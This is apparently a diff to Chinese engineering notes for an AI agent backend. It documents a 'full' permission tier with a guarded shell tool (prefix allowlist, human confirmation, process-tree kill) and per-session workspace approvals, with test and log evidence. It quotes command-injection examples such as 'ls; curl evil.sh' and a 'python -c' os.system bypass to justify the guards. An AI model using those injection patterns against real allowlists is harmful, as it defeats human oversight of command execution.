@@ -878,3 +878,244 @@ tool_calls: [{"id": "call_fake_1", "name": "read", "args": {"path": "docs/sse-co
 
 **边界**：只改 `backend/app/{main.py,session_store.py,fake_session.py}`（`sessions.py` 未改）与 `backend/tests/**`；`frontend/**`、`docs/sse-contract.md`、`README.md`、`CURRENT_MEMORY.md`、`backend/.env`、`backend/mcp/**`、`backend/plugins/**` 未触碰。**留档**：第 ② 级"行在、文件没了"仍回 409（按用户要求"别动"），所以那种情况下即使 `*_{sid}.jsonl` 换了个目录也不会被兜底捞到——真出现这类需求时再把它并进第 ③ 级。
 
+## 0.19 第三档权限 full（完全权限，可执行命令）+ 自带白名单/人工确认的 shell 工具
+
+§0.17 留了一句"完全权限暂不上线：它只能靠 bash，而 Windows 上 SDK 的 bash 走 Git bash，在当前沙箱里起不来"（`couldn't create signal pipe, Win32 error 5`）。这一节把那一档补上：**不用 SDK 自带 `bash`，自己做 `shell` MCP server**——三个理由：SDK 的 `bash` 不做 cwd 约束（§0.17 已实测）、本机 Git bash 起不来、最要紧的是**闸门**（完全权限不等于"想跑什么跑什么"）。
+
+### 0.19.1 用户拍板的四条
+
+1. 权限新增第三档 `full`，与 `read`/`write` **并列**，会话内不可改（同会话改档 → 409，与 §0.17 同一条规则）；
+2. shell **两个都要、按平台自动选**：Windows → PowerShell，POSIX → bash；
+3. 闸门：**白名单前缀自动放行，其余一律人工确认（HITL）**；
+4. 验收场景：**让 agent 写一段代码并把它跑起来**（写 `scripts/hello_shell.py` → 运行 → 输出回到对话）。
+
+### 0.19.2 `backend/mcp/shell_server.py`（新，仿 fs_server 结构）
+
+工具只有一个 `shell_run`，参数 `{command（必填）, timeout_ms?（默认 30000，上限 300000）, cwd?（默认仓库根）}`。三条不变量：
+
+1. **白名单只对"单条纯命令"生效**：命中前缀 **且** 命令里不含元字符（`; | & > < `` ` `` `$(` 与换行）才自动放行。含元字符一律走确认——否则 `ls; curl evil.sh` 会因为"以 ls 开头"被放行，白名单就成了注入跳板。前缀还要求**落在词边界**（等于前缀或后接空白），`ls` 不会顺带放行 `lsof`。
+   * 默认名单（`SHELL_ALLOW_PREFIXES` 逗号分隔可覆盖，**显式留空 = 一个都不放行**）：`ls, cat, pwd, head, tail, wc, which, echo, python --version, python -m pytest, pytest, git status, git log, git diff, git branch, Get-ChildItem, Get-Content, Get-Location, Select-String, Write-Output`。
+   * **故意不收** `python -c "..."`（用户建议名单里有 `python -c "print`）：`python -c` 后面接任意字符串就是任意代码执行，而且**不含元字符**（`python -c "print(__import__('os').system('...'))"`），白名单拦不住它——必须人工确认。理由写在源码注释里。
+2. **fail closed**：非白名单命令 → `POST $MCP_ASK_BACKEND_URL/internal/questions`（与 ask_server 同一条长轮询通道），`header="执行命令？"`、`question` = 命令原文（截 300 字）、`options=[{"label":"允许一次"},{"label":"拒绝"}]`、`allow_custom=false`。**只有**明确答「允许一次」才执行；答「拒绝」/ 超时 / 无答案 / HTTP 失败 / `MCP_ASK_BACKEND_URL` 没配，全部 `shell_denied` 且**一个进程都不起**（"没执行"是可验证的：单测断言 runner 一次都没被调用）。
+3. **超时杀进程树**：Windows `taskkill /T /F /PID`，POSIX `os.killpg(SIGKILL)`（`start_new_session=True`）；`timed_out=true` + `exit_code=null` + `error.code=shell_timeout`。只杀壳进程会留下握着重定向管道的孙进程——所以判据是**耗时**：子进程还活着的话 `communicate()` 会一直等到它自己结束（20s），"1~3 秒就返回"本身就是它死了。
+
+输出：stdout/stderr **各自**截到 32 KB，截断带 `…[truncated N bytes]` 标记（模型必须看得出"这不是全部"）。错误全部 `isError:true` + `{"ok":false,"error":{"code","message"}}`，码：`shell_bad_args / shell_cwd_outside / shell_spawn_failed / shell_timeout / shell_denied`。cwd 校验与 `fs_server.resolve_target` 同源（`resolve()` + `is_relative_to(root)`，越界/软链逃逸/`..` 同一个出口）。每次调用往 stderr 写一行 JSONL trace（`run` / `result` / `confirm_request` / `confirm_response` / `refused`）。`SHELL_BIN` 覆盖可执行文件（换壳/测试）。
+
+### 0.19.3 三档接线（`backend/app/{modes,mcp_config,session_store,main}.py`）
+
+* `PERMISSIONS = ("read", "write", "full")`，`DEFAULT_PERMISSION` 仍是 `read`（执行权限绝不能被省略拿到）；`normalize_permission` 接受 `full`；台账里旧行（没有 `permission` 键）仍回落 `read`，读侧不回头改写历史行。
+* `spec_for(mode, "full")` = `write` 的**超集**：`mcp_servers` 里 `fs` 与 `shell` 同时在（work → `ask,agents,cordis,search,fs,shell`；outbound 再带 `voice`），SDK 工具面不变；提示词 = 原模式提示词 + `_WRITE_PROMPT` + `_SHELL_PROMPT`（写清"可执行命令 / 白名单自动放行 / 其余弹确认 / cwd 默认仓库根 / 被拒不许换写法重试"，因为模型只看得见 `mcp` 这一个网关工具，不点名它就猜不到 `shell_run`）。
+* `chat + full` → **422** `ModePermissionConflict`，detail 与 write 同句式：`chat mode does not support full permission; use mode=work`（能被执行命令的纯对话会话不存在）。
+* `mcp_config` 注册 `shell` server（绝对解释器 + `backend/mcp/shell_server.py`），注入 env `{"SHELL_ROOT": 仓库根, "MCP_ASK_BACKEND_URL": ask_backend_url()}`（未配时回落 `http://127.0.0.1:8000`，与 ask_server 的默认一致）。`requestTimeoutMs = 900_000`：必须**大于**一次确认可能的等待——阶梯是 后端问题 TTL 300s < `shell_server` HTTP 等待 540s，再加一条命令自身的上限 300s = 840s < 900s；给短了，SDK 会在用户还在想的时候先把调用判死。
+* `/state` 与 `/sessions` 的 `permission` 字段原样带 `full`（现有代码已回字段，本档只多一个合法值 + 常量/注释更新）。
+
+### 0.19.4 测试与真机证据
+
+* `cd backend && python -m pytest` → **646 passed**（基线 600 + 新增 46：`tests/test_shell_guard.py` 38 条 + `tests/test_modes.py` 的 full 段 8 条），全绿。**注意跑之前要设 `NO_PROXY`**（见下条环境事实），否则 `tests/test_endpoints.py::test_mock_mode_runs_the_real_sdk` 会红。
+* **环境事实（不是本档的 bug，但会咬住任何"真模型/真 SDK"的验收）**：这台机器开着系统代理 `ProxyEnable=1 / ProxyServer=127.0.0.1:10090`，SDK 的原生 HTTP 客户端会走它并拿到 **HTTP 502 Bad Gateway**（回合里只有 3 次 `retry` 然后 `agent_settled`，一个 delta 都没有）。判据：*不含任何 app 代码* 的探针直接 `super_sdk.Session.create(...)` 也复现（连本地 `MockLLMServer` 一条请求都收不到），而同一台机器上 python `urllib` 直连 vLLM 200、经该代理 200（`curl.exe -x 127.0.0.1:10090` 却 502）。**解法：给后端进程设 `NO_PROXY=<主机列表>`**——必须是列表形式，`NO_PROXY='*'` 实测无效：`NO_PROXY=10.138.50.151,127.0.0.1,localhost` 之后 SDK 立刻能出字（`text_delta:'你好'`），`test_mock_mode_runs_the_real_sdk` 也转绿（646 passed）。这不是仓库配置项的问题：`backend/.env` 未改，建议由用户按需在启动环境里设（本档不擅自往 `.env` 写环境事实）。
+* `python scripts/verify_shell.py`（真机，真 PowerShell，假后端按脚本答「允许一次」/「拒绝」）→ **ALL PASS**：
+
+```
+[PASS] 1. 白名单 `echo hello` 自动放行（无确认）
+        rc=0 auto_approved=True stdout='hello\r\n' 确认请求数=0 duration_ms=588
+[PASS] 2. 非白名单命令 → 确认 → 允许一次 → 执行
+        rc=0 stdout='ok\r\n' header='执行命令？' options=['允许一次', '拒绝'] allow_custom=False duration_ms=1021
+[PASS] 3. 答「拒绝」→ shell_denied 且没有副作用
+        isError=True code=shell_denied out.txt_exists=False 确认请求数=1
+[PASS] 4. `Start-Sleep 5` + timeout_ms=500 → 超时、<3s 返回、进程树已清理
+        isError=True timed_out=True exit_code=None code=shell_timeout 耗时=0.62s 6s后标记文件存在=False
+[PASS] 5. 100KB 输出 → stdout 截到 32KB 档并带 truncated 标记
+        rc=0 stdout_bytes=32795 head_bytes=32768 标记=…[truncated 67234 bytes]
+```
+
+* **PowerShell 在这台机器上能从后端进程里起起来**（这是上一档卡住的那一点）：`verify_shell.py` 五条全部是真 PowerShell 子进程（`echo hello` rc=0、`Write-Output ok` rc=0、`Start-Sleep` 被 `taskkill /T /F` 收掉、100KB 输出被截到 32KB 档）；`shell_server` 的 trace 里能看到真实 argv0 = `powershell`。
+* **真机 + 真模型验收（验收场景 ④"让 agent 写一段代码并把它跑起来"）**：`uvicorn` 端口 8033、`AGENT_MODE=real` / `provider=local` / `qwen3.8-27b` / `SESSION_PERSIST=0` / `MCP_ASK_BACKEND_URL=http://127.0.0.1:8033` / `NO_PROXY=10.138.50.151,127.0.0.1,localhost`，`POST /agent/stream {permission:"full"}`——SSE 原文（截关键行）：
+
+```
+[session] s-fded8220
+[tool_start] mcp args={"action":"call","server":"fs","name":"fs_write","arguments":{"path":"scripts/hello_shell.py","content":"print('hello from shell_run')\n","overwrite":true}}
+[tool_end]   mcp is_error=False preview={"ok":true,"path":"scripts/hello_shell.py","bytes":30,"created":true,...}
+[tool_start] mcp args={"action":"call","server":"shell","name":"shell_run","arguments":{"command":"python scripts/hello_shell.py","timeout_ms":30000}}
+[question] id=q-78f3df header='执行命令？' options=['允许一次','拒绝'] question='python scripts/hello_shell.py'
+[answer]    -> 允许一次 {'ok':True,'question_id':'q-78f3df','answer':{'labels':['允许一次'],'custom':None}}
+[tool_end]   mcp is_error=False preview={"ok":true,"command":"python scripts/hello_shell.py","cwd":"…\\super agent","exit_code":0,"timed_out":false,"duration_ms":604,"auto_approved":false,"stdout":"hello from shell_run\r\n","stderr":""}
+[done] {"session_id":"s-fded8220","stop_reason":"settled"}
+  --- assistant text ---
+  两件事都完成了：1) fs_write — 成功创建 scripts/hello_shell.py（30 字节）… 2) shell_run — 执行 python scripts/hello_shell.py，exit_code 0，真实输出：hello from shell_run
+```
+
+  也就是说：写文件走 `fs`、执行走 `shell`、`python scripts/hello_shell.py` **不在白名单**（`python -c`/`python <脚本>` 都要人点头）所以弹了确认、点了「允许一次」才跑、`stdout` 的 `hello from shell_run` 原样回到对话里。
+
+* **同一套真机上的"拒绝"场景**（第二个会话 `s-d0c30560`）：
+
+```
+[tool_start] mcp args={"action":"call","server":"shell","name":"shell_run","arguments":{"command":"echo x > C:\\…\\backend\\_e2e_side.txt"}}
+[question] id=q-b0c54c header='执行命令？' options=['允许一次','拒绝'] question='echo x > …_e2e_side.txt'
+[answer]    -> 拒绝 {'ok':True,'question_id':'q-b0c54c','answer':{'labels':['拒绝'],'custom':None}}
+[tool_end]   mcp is_error=True preview={"ok":false,"error":{"code":"shell_denied","message":"用户没有批准这条命令（拒绝、超时或确认通道未就绪），命令没有执行。…"}}
+副作用文件存在 = False
+```
+
+  带 `>` 元字符的命令即使前缀是白名单里的 `echo` 也走了确认；拒绝后 `shell_denied` 且文件没被创建。另有一次**无人应答**的对照（同一命令、不回答）：`shell_server` 的 trace 是 `confirm_request → 300s 后 confirm_response allowed=false → refused shell_denied`，即后端问题 TTL 到点超时也算拒绝，命令同样没执行。
+
+**边界**：新增 `backend/mcp/shell_server.py`、`backend/tests/test_shell_guard.py`、`scripts/verify_shell.py`；改 `backend/app/{modes.py,mcp_config.py,session_store.py,main.py}`（后两个实质是常量/注释与既有逻辑的复用）、`backend/tests/test_modes.py`、`backend/.env.example`、本文件。**未触碰**：`frontend/**`、`docs/sse-contract.md`、`README.md`、`CURRENT_MEMORY.md`、`backend/.env`、`backend/plugins/**`、`backend/app/tools/**`、`backend/cordis/**`、`backend/app/sessions.py`。**留档**：①`shell_run` 不做沙箱隔离（这就是非白名单必须人工点头的原因），白名单里的 `python -m pytest` / `git branch` 会执行仓库内可恢复的破坏性动作（`git branch -D`、pytest 会 import 仓库代码），要更严就缩 `SHELL_ALLOW_PREFIXES`；②确认等待默认 540s、问题 TTL 默认 300s：人类想有更长的思考时间要同时调 `QUESTION_TIMEOUT_SECONDS` 与 `SHELL_ASK_HTTP_TIMEOUT_SECONDS`（并保持 < `requestTimeoutMs` 900s）。
+
+## 0.20 会话级工作目录（workspace）+ 目录外访问申请权限（docs/plan-ui.md §7.5）
+
+§0.17/§0.19 的 fs 与 shell 一直把"根"写死在**仓库根**：`mcp_config` 渲染 `.mcp.json` 时注入
+`FS_WRITE_ROOT=<仓库根>` / `SHELL_ROOT=<仓库根>`。这一节把根换成**会话自己的工作目录**，并把"越界"
+从"一律拒绝"改成"当场问用户、批准后本会话记住"。
+
+### 0.20.1 ⚠️ 这一版的边界：**SDK 自带的读工具不受 workspace 约束**
+
+**必须说清楚：`read` / `ls` / `grep` / `find` 是 SDK 自带工具，不受我们的 workspace 约束，也不由我们控制**
+（§0.17.1 已实测：SDK 对 `read` 完全不做 cwd 校验，读 `C:\Windows\win.ini` 成功）。所以：
+
+* "目录外访问要申请权限"在**这一版只覆盖我们自己的工具**：`fs_write` / `fs_edit` / `shell_run`；
+* **读类工具仍然能读任意路径**——模型读一个 workspace 外的文件不会弹任何确认，也不会失败；
+* 因此**不许**在提示词里写"你不能读工作目录外的文件"这种假话。现在 `_WRITE_PROMPT` 反过来主动
+  说明这一点（"fs 只管写入：read/ls/grep/find 这些读工具不受工作目录约束，所以不要声称
+  「工作目录外的文件我读不到」"），`_SHELL_PROMPT` 同理写明"命令本身不做沙箱隔离"；
+* 要真把读也管住，得让模型改用我们自己的 `fs_read` 之类工具（或换掉 SDK 的工具面）——那是**另一项**，
+  本轮没做（委托方明确要求"先别做，报回来另开一项"）。
+
+### 0.20.2 workspace 是会话属性，会话内固定
+
+| 位置 | 变化 |
+|---|---|
+| `POST /agent/stream` | 新增 `workspace: str \| null`（绝对路径；省略/空白 = 仓库根）。校验 `workspace_from_request()`：非绝对路径 → 422 `workspace must be an absolute path, got '…'`；不存在 → 422 `workspace does not exist: <abs>`；是文件 → 422 `workspace is not a directory: <abs>`。归一化 = `Path(...).resolve()` |
+| 同会话换 workspace | **409** `{"detail":"workspace is fixed for this session; start a new session to switch"}`（`SessionWorkspaceConflict`，与 mode/permission 同款；判定顺序 mode → permission → workspace） |
+| `sessions.SessionEntry` | 新增 `workspace: str = DEFAULT_WORKSPACE` |
+| `session_store` | 新增 `DEFAULT_WORKSPACE`（= `ROOT_DIR`）、`coerce_workspace()`、`entry_workspace()`、`normalize_workspace()`；台账行 `workspace` **只在建行时写**（与 `mode`/`permission` 一样），**旧行缺这个键 → 回落仓库根**（那些会话本来就是以仓库根建立的，这是真话，不是猜）；读侧不回头改写历史行 |
+| `GET /agent/{sid}/state` | 多一个 `workspace` |
+| `GET /sessions` | 每行多一个 `workspace`（`SESSION_PERSIST=0` 的活会话分支同样给） |
+
+`Session.create(cwd=workspace)`：`_create_session(..., workspace=)` → `_spawn_session(..., workspace=)` →
+`kwargs["cwd"] = workspace or settings.cwd`（`settings.cwd` 留给"读历史 transcript"和子智能体那两条路径）。
+
+### 0.20.3 fs / shell 的根跟着 workspace 走
+
+* `mcp_config.render_mcp_config(mode=, permission=, workspace=)`（`render_mcp_config_text` /
+  `write_mcp_config` 同步加 `workspace`）→ `fs` 的 `env.FS_WRITE_ROOT = workspace`，`shell` 的
+  `env.SHELL_ROOT = workspace`。**两个 server 各用自己那个已有的变量名装同一个目录**，不新造第二个名字
+  （多一个名字就多一处能漂的地方）。
+* **`fs` 也拿到 `MCP_ASK_BACKEND_URL`**（本轮新加，`test_modes.py` 里两条断言随之从"只有根"改成
+  "根 + 通道"）：越界写要经 `POST /internal/questions` 申请，没这个 URL 就是 fail closed。子进程本来也
+  继承后端环境，显式钉进快照是为了"排查为什么被拒"时一眼可见。
+* **`fs` 的 `requestTimeoutMs` 60_000 → 600_000**：越界写现在可能停下来等人点头（阶梯 后端 TTL 300s
+  < fs 的询问 HTTP 超时 540s < 600s）；给 60s 会把正在思考的用户直接判死（与 shell 那条同源）。
+* `.mcp.json` 因此**随 workspace 变化**；"内容逐字节相同就不动文件"那条逻辑原样保留（同一 workspace
+  再渲染一次仍不动 mtime，换 workspace 才写）。
+
+### 0.20.4 越界 → 申请权限（**本会话记住**，内存、随会话关闭失效）
+
+1. **`POST /internal/questions` 增加可选 `grant: {kind:"outside_path", path}`**；`/agent/{sid}/answer`
+   收到答案是「允许」（`GRANT_ALLOW_LABEL = "允许"`，只看 labels，自定义答案与超时都不算）时，把该
+   `question_id` 对应的 `path` 记进**这个 sid 的 grants 列表**（`Runtime.grants`，内存字典）。
+   问题表本身（`questions.py`，契约 §3.3）**一行没改**——grant 用 `Runtime._question_grants` 侧表
+   跟着 question_id 走，答完就 `pop`（一问最多授权一次）。未知 `kind` 只记日志、不授权。
+2. **`GET /internal/grants`**（loopback-only，与 `/internal/questions` 同一套活跃 turn 归属）→
+   `{"grants": [...], "session_id": <sid|null>}`。三种答案，各有理由：
+   * 没有活跃 turn → **409 `no active turn`**（与 `/internal/questions` 一致：大声报错，不是悄悄空表）；
+   * 恰好一个会话在 stream → 它的 grants（MCP 子进程不带 session id，这是唯一能诚实归属的情形）；
+   * 两个及以上在 stream → **空列表 + 一条 warning**。授权是**按会话**的，猜或取并集等于把 A 会话
+     批准的东西给 B 会话；"说不清是谁在问"时安全的答案是"再问一次用户"。
+3. **`fs_server.resolve_target` 越界时**：先 `GET /internal/grants`，目标落在任一已授权路径之下
+   （`is_relative_to`）→ 直接放行；否则 `POST /internal/questions`
+   （`header="访问工作目录外的路径？"`、`question` = 操作 + 目标路径 + 当前工作目录、`options=[{"label":"允许"},{"label":"拒绝"}]`、
+   `allow_custom=false`、`grant={kind:"outside_path", path:<该路径>}`）；答「允许」→ 放行；
+   拒绝 / 超时 / 没有 `MCP_ASK_BACKEND_URL` → **`fs_outside_root`**（错误码不变，message 改成
+   "未获授权：…而用户没有批准这次越界访问（拒绝、超时或没有确认通道）"）。
+   * **授权粒度 = 被请求的那个路径本身**（最小权限）：同一目标再写一次直接放行，换一个目标要再问一次。
+   * **写操作只有在 permission=write/full 时才会走到这里**：read 档根本不挂 `fs` 服务器，所以只读档
+     天然没有落盘能力，也不需要在这里判档位（这条写在 `fs_server.py` 的注释里）。
+4. **`shell_server.resolve_cwd`** 走同一套（同名函数：`granted_paths` / `_covered_by_grant` /
+   `request_outside_cwd`），越界未获批准仍是 `shell_cwd_outside`。**但 `shell_run` 的命令本身无法做
+   路径级约束**（它就是想跑什么跑什么）：shell 侧的边界只有两条 —— ① 只有 `permission=full` 才挂这个
+   server（现状已如此）；② `cwd` 必须解析在工作目录内、出界要人点头。命令能碰什么靠**白名单 + 逐条人工
+   确认**，不靠路径拦截——这条写进了 `shell_server.py` 的模块 docstring 与 `_SHELL_PROMPT`。
+5. **能力仍按 permission 档**：授权只解锁"已经挂在你面前的那些工具"。批准记录本身不带权限判定——
+   read 档没有 fs/shell 可解锁，write 档批的是 fs 读写，full 档才可能有 shell 执行。
+6. **授权随会话关闭失效**：`Runtime._on_session_closed`（`registry.close()` / 回收器都走它）里
+   `grants.pop(sid)`。**不做永久授权**。
+
+### 0.20.5 `GET /fs/browse?path=<abs|空>`（服务端目录浏览器）
+
+返回 `{"path": <abs|null>, "parent": <abs|null>, "entries": [{"name","path","is_dir":true}]}`：
+
+* 空 `path` → 根：Windows 列出**存在的盘符**（`C:\`…），POSIX 是 `["/"]`，此时 `path`/`parent` 都为 `null`；
+* **只列目录**，文件在返回前就被滤掉（它不能用来读数据）；`parent` 在根上为 `null`（`Path.parent == self`）；
+* **不受 workspace 限制**——它就是"选目录"用的，必须能到处看；
+* 错误码：相对路径 → **422** `path must be an absolute path, got '…'`；不存在 / 是文件 → **404** `not a directory: <abs>`；列不动（权限）→ **403**；
+* 是普通端点（不像 `/internal/*` 那样只收 loopback），前端直接调。
+
+### 0.20.6 证据（2026-12-23，本机）
+
+* `cd backend && NO_PROXY=10.138.50.151,127.0.0.1,localhost python -m pytest` → **678 passed**
+  （基线 646 + 新增 32：新文件 `tests/test_workspace.py` 29 条 + `tests/test_shell_guard.py` 3 条
+  ——shell 的 cwd 越界同样走申请：已批准放行 / 允许 / 拒绝）。`.mcp.json`/mode 那 6 条旧测试随
+  签名与 env 变更同步改写（`test_modes.py`：4 个 factory + `_write_mode` 的 `prepare` 各加一个
+  `workspace` 形参；两条 `fs.env` 断言改成"根 + MCP_ASK_BACKEND_URL"）。
+* `python scripts/verify_workspace.py`（真机：`AGENT_MODE=fake`、独立 `SESSION_DIR`/`MCP_CONFIG_PATH`、
+  `SHELL_ALLOW_PREFIXES` 默认、随机端口；fs 是真子进程 + 真 MCP stdio 帧）→ **ALL PASS / 退出码 0**：
+
+```
+[PASS] 1a. /state.workspace == A          [PASS] 1b. /sessions 该行 workspace == A
+[PASS] 2a. 换 workspace 是 409             [PASS] 2b. detail 说明 workspace 在会话内固定
+[PASS] 3a. .mcp.json 的 FS_WRITE_ROOT == A [PASS] 3b. 越界申请通道也写进了快照（MCP_ASK_BACKEND_URL）
+[PASS] 4a. 写 A 内成功（工作目录内）        [PASS] 4b. 写 A 内不弹任何问题
+[PASS] 4c. 越界写：答「允许」→ 真的写进去了 [PASS] 4d. 问题帧形状对（header/options/allow_custom/grant）
+[PASS] 4e. 批准过之后第二次写同一目标：直接放行（本会话记住）
+[PASS] 4f. 答「拒绝」→ fs_outside_root（未获授权）且一个字节都没写
+[PASS] 5a. /fs/browse 200                  [PASS] 5b. 列出 A 的子目录、不含 a-file.txt
+[PASS] 5c. parent 指向上一级               [PASS] 5d. 空 path 列根（C:\ D:\ E:\）
+```
+
+* **真实 question 帧**（fs 越界写时 fs_server 发出去的那个 body，原文）：
+
+```json
+{"header": "访问工作目录外的路径？",
+ "question": "写入工作目录之外的路径：C:\\…\\outside-b\\allowed.txt（本会话的工作目录是 C:\\…\\workspace-a）。请求来自工具参数 path='…\\outside-b\\allowed.txt'。允许后本会话内记住这个路径。",
+ "options": [{"label": "允许"}, {"label": "拒绝"}],
+ "multi_select": false, "allow_custom": false,
+ "grant": {"kind": "outside_path", "path": "C:\\…\\outside-b\\allowed.txt"}}
+```
+
+* **答「拒绝」时的返回**（原文）：
+
+```json
+{"ok": false, "error": {"code": "fs_outside_root",
+ "message": "未获授权：'C:\\\\…\\\\outside-b\\\\denied.txt' 解析为 C:\\…\\outside-b\\denied.txt，在工作目录 C:\\…\\workspace-a 之外，而用户没有批准这次越界访问（拒绝、超时或没有确认通道）。不要换写法重试同一条；请如实告诉用户这个路径需要他批准。"}}
+```
+
+  且 `denied.txt` 事后**不存在**（拒绝时一个字节都没落盘）。
+* 真机 `/sessions` 行（workspace 字段原文）：`{"session_id":"s-54dd826f","permission":"write",
+  "workspace":"C:\\…\\run-40ef425e\\workspace-a",…}`；`/fs/browse?path=<A>` 返回
+  `{"path":"C:\\…\\workspace-a","parent":"C:\\…\\run-40ef425e","entries":[{"name":"sub-one",…},{"name":"sub-two",…}]}`
+  （`a-file.txt` 不在里面）。
+
+### 0.20.7 本轮改动的文件 + 发现的其他窟窿（没修，报给委托方）
+
+新增：`backend/tests/test_workspace.py`、`scripts/verify_workspace.py`、本节。
+改动：`backend/app/{session_store,sessions,mcp_config,main,modes}.py`、
+`backend/mcp/{fs_server,shell_server}.py`、`backend/tests/{test_modes,test_shell_guard}.py`。
+未触碰：`frontend/**`、`docs/sse-contract.md`、`docs/plan-ui.md`、`README.md`、`CURRENT_MEMORY.md`、
+`backend/.env`、`backend/plugins/**`、`backend/app/tools/**`、`backend/cordis/**`、`backend/app/questions.py`。
+
+**已发现、本轮未修的其它窟窿（按委托方要求报回，不在这一版动手）**：
+
+1. **读类工具越界**（本节 §0.20.1，已知限制，最大的一条）。
+2. **子智能体会话的 cwd 仍是仓库根**：`_create_child_session()` → `_spawn_session(persist=False)` 没带
+   workspace，而 `AgentsManager` 的 factory 签名不收它。子智能体的 `read/ls/grep/find` 因此以**仓库根**
+   为 cwd（它们本来就只读、且 SDK 读工具不做 cwd 校验，所以这条更接近"不一致"而非"越权"）。修它要动
+   `backend/app/agents.py`（本轮边界外）。
+3. **`GET /messages` / 读历史 transcript 的那条 `_spawn_session` 仍用 `settings.cwd`**：为保持历史会话
+   行为不变故意没动。
+4. **`/fs/browse` 不做任何限制**：它是普通端点、能列任意目录。前端是本机回环所以现在没问题；一旦后端
+   被暴露到非回环地址，这个端点就是"任意目录枚举"。要收紧就把它与 `/internal/*` 一样加 loopback 判定
+   （但那会和 CORS 里的 `localhost:5173` 开发形态冲突，需要一并决定）。
+5. **`.mcp.json` 是"最后一台会话赢了"的共享快照**：两个不同 workspace 的会话并发创建时，谁的
+   `prepare_mcp` 后跑谁的内容落盘（`Session.create` 的快照仍受 create 锁保护，所以**不会**挂错 server；
+   但磁盘上那份文件只反映最后写的那台）。与 §0.19 的 mode 情况同源，本轮只是把"会随 workspace 变"这一
+   点补上。真要根治得让每个会话有自己的 `MCP_CONFIG_PATH`/cwd 副本（sdk-notes §24 的形状限制）。
+
